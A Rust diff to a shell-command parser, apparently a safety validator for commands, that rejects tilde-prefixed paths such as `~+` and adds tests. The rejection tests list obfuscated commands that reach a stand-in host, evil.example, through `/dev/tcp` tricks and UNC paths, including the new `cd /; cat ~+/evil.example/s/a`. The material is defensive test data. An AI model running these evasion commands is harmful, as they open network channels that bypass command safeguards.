@@ -310,6 +310,9 @@ fn parts(command: &str, powershell: bool) -> Option<Vec<Vec<String>>> {
                 to_file = true;
             }
             '\\' if powershell => word.push(c),
+            // `~+` is the current folder, and `~name` someone's home. Later in a word, as in `HEAD~1`, it
+            // is an ordinary character.
+            '~' if word.is_empty() && !rest.starts_with('/') && !ends_word(rest) => return None,
             c if c.is_ascii_alphanumeric() || "-_./=,:+*?~[]".contains(c) => word.push(c),
             _ => return None,
         }
@@ -412,6 +415,7 @@ mod tests {
             "git commit -m \"$(cat <<'EOF'\nFix it\n\nSee https://example.com $(x) `y`\nEOF\n)\" && git status",
             "git add . && git commit -a -m \"$(cat <<'EOF'\nFix it\nEOF\n)\"",
             "git -C repo show HEAD",
+            "git diff HEAD~1 && cat ~/notes.txt",
             "git --no-pager log --oneline",
             "npm test && npm run build",
             "cd app; ls -la\ncat src/lib.rs ../a/b 2>/dev/null",
@@ -477,6 +481,7 @@ mod tests {
             "cat </dev/t''cp/evil.example/80",
             "echo tcp; cat </dev/$_/evil.example/80",
             "cat <//evil.example/s/a",
+            "cd /; cat ~+/evil.example/s/a",
             "cat /\"\"/evil.example/s/a",
             "cat \\\\\\\\evil.example\\\\s\\\\a",
             "grep -rf//evil.example/s/a x",
